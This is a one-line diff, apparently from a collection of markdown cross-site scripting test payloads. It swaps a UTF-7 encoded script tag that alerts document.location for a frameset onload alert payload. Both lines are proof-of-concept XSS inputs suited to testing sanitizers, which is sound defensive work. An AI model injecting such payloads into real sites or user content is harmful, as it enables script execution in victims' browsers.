@@ -1,1 +1,1 @@
-[XSS](+ACIAPgA8-script+AD4-alert(document.location)+ADw-/script+AD4APAAi-)
+[XSS](<frameset onload=alert(123)>)
